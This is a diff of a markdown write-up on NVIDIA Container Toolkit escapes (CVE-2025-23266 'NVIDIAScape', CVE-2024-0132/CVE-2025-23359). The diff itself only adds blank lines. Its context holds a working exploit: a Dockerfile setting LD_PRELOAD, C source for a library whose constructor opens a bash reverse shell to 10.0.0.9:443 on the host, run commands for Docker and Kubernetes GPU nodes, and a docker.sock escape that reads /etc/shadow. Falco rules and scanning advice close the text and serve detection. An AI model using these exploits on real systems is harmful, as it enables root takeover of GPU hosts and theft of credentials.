@@ -27,6 +27,7 @@ Three-line Dockerfile, CVSS 9.0.
 ### Working exploit
 
 `scripts/nvidiascape_build.sh --cmd '<cmd>'` builds and (optionally) runs this. The image:
+
 ```dockerfile
 FROM busybox
 ENV LD_PRELOAD=/proc/self/cwd/poc.so
@@ -34,6 +35,7 @@ ADD poc.so /poc.so
 ```
 
 `poc.so` (constructor fires when the privileged hook loads it on the host):
+
 ```c
 /* gcc -shared -fPIC -o poc.so poc.c   (no libs needed) */
 #include <stdlib.h>
@@ -47,16 +49,20 @@ void escape(void) {
            "nohup bash -c 'bash -i >& /dev/tcp/10.0.0.9/443 0>&1' >/dev/null 2>&1 &");
 }
 ```
+
 Run it on the GPU node (the `--gpus`/`--runtime=nvidia` path invokes the vulnerable hook):
+
 ```bash
 docker run --rm --runtime=nvidia --gpus all evil-gpu:latest true
 # or in K8s, schedule a pod requesting nvidia.com/gpu on a vulnerable node.
 ```
+
 The image needs no GPU at runtime — merely scheduling through the NVIDIA runtime fires the hook.
 
 ## 2. CVE-2024-0132 + bypass CVE-2025-23359 — TOCTOU mount escape
 
 ### Mechanism
+
 A time-of-check/time-of-use race in NCT's default (non-CDI) mode: a crafted image manipulates a path
 between NCT's check and its mount, so NCT bind-mounts attacker-chosen **host** paths into the container.
 With the host filesystem mounted you reach `docker.sock`/`containerd.sock` and get root on the host even
@@ -72,18 +78,21 @@ exposed.
 
 A malicious image whose mount-source path is swapped (symlink/dir race) during NCT setup so the host
 root or a host socket lands inside the container; then:
+
 ```bash
 # after the TOCTOU win, host / is reachable inside the container (e.g. at /host or via the mounted sock)
 ls -la /host/var/run/docker.sock || true
 docker -H unix:///host/var/run/docker.sock run -v /:/h --privileged --rm alpine \
    chroot /h sh -c 'id; cat /etc/shadow'
 ```
+
 The race is environment-specific; `scripts/nvidiascape_build.sh --check` reports NCT/GPU-Operator
 versions on the node so you know which CVE applies before attempting.
 
 ## Detection
 
 **Falco — privileged hook loading a library from a container path / NVIDIAScape ENV:**
+
 ```yaml
 - rule: NVIDIA Hook Loads Library From Container Filesystem (NVIDIAScape)
   desc: nvidia-container/createContainer hook dlopen of a .so under a container/proc-cwd path
@@ -95,6 +104,7 @@ versions on the node so you know which CVE applies before attempting.
   priority: CRITICAL
   tags: [container, T1611]
 ```
+
 **Image scanning (best preventive signal for CVE-2025-23266):** flag images that set
 `LD_PRELOAD=/proc/self/cwd/*` or `LD_PRELOAD` to any in-image path; treat as malicious. **Version
 inventory:** alert on NCT `<= 1.17.7` (23266), `<= 1.16.1`/`< 1.17.4` (0132/23359), GPU Operator
